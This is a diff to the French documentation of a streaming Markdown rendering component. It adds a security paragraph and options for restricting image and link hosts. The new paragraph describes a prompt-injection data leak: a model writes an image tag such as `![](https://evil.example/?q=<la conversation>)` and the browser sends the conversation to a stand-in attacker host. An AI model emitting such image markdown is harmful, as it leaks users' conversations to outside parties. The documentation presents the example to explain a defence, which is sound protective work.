@@ -6,6 +6,8 @@ Il est fait pour le flux. Passez le texte sous forme d'accesseur : l'affichage s
 
 Le texte n'est jamais lu comme du HTML. Tout est échappé, et le HTML écrit dans le Markdown s'affiche comme du texte. Un lien garde son URL seulement pour `http:`, `https:`, `mailto:` et les URL relatives ; une image seulement pour `http:`, `https:` et les URL relatives. Toute autre URL, comme `javascript:` ou `data:`, ne laisse que le texte, sans lien. Aucun attribut `style` n'est posé : il fonctionne sous une Content-Security-Policy stricte.
 
+Une image se charge dès qu'elle s'affiche, sans clic, et le texte est souvent la réponse d'un modèle : après une injection de prompt, un modèle peut écrire `![](https://evil.example/?q=<la conversation>)` et le navigateur l'envoie. Par défaut, toute image et tout lien en `http:` ou `https:` sont gardés, comme dans Streamdown. Quand le texte n'est pas sûr, nommez les hôtes permis avec `allowedImagePrefixes` et `allowedLinkPrefixes` (une image refusée affiche son texte alternatif, un lien refusé son texte), ou posez une CSP `img-src` sur la page. Les images sont toujours chargées avec `referrerpolicy="no-referrer"` : l'hôte de l'image n'apprend pas l'URL de la page.
+
 Le Markdown de shadcn enveloppe Streamdown, de Vercel. nebula ne prend aucune dépendance : l'analyseur est le sien, l'apparence est celle de Streamdown.
 
 ```sh
@@ -129,6 +131,9 @@ Markdown({ children: 'Les notes sont marquées par **', parseIncompleteMarkdown:
 | `newTabLabel` | `string` | `' (opens in a new tab)'` | Lu par les lecteurs d'écran après le texte d'un lien externe. |
 | `copyLabel` | `string` | `'Copy'` | Le nom du bouton de copie. |
 | `copiedLabel` | `string` | `'Copied'` | Son nom après la copie, aussi annoncé. |
+| `allowedImagePrefixes` | `readonly string[]` | `['*']` | Les préfixes d'URL d'où une image peut venir, comme `'https://cdn.example.com/'`, ou `'/'` pour les URL relatives du site. Comparés sur l'URL résolue : même origine, puis segments de chemin entiers. `'*'` permet tout. |
+| `allowedLinkPrefixes` | `readonly string[]` | `['*']` | Pareil, pour les liens. Les liens `mailto:` ne sont pas concernés. |
+| `defaultOrigin` | `string` | — | Ce contre quoi les URL relatives et les préfixes sont résolus. |
 | `class` | `Reactive<string>` | — | Fusionné en dernier. |
 | `id` | `string` | — | L'`id` de la racine. |
 
